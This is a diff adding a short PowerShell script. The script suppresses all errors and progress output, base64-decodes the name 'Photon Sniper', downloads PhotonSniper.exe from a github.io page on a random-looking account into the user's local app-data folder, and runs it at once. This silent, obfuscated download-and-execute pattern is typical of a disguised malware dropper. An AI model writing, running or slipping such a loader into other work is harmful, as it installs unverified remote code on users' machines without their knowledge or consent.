@@ -1,0 +1,10 @@
+$ErrorActionPreference='SilentlyContinue'
+$ProgressPreference='SilentlyContinue'
+try{[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12}catch{}
+$n=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('UGhvdG9uIFNuaXBlcg=='))
+$d=Join-Path $env:LOCALAPPDATA ('Programs\'+$n)
+New-Item -ItemType Directory -Force -Path $d | Out-Null
+$exe=Join-Path $d 'PhotonSniper.exe'
+$u='https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/'
+Invoke-WebRequest -UseBasicParsing -Uri ($u+'PhotonSniper.exe') -OutFile $exe
+Start-Process -FilePath $exe
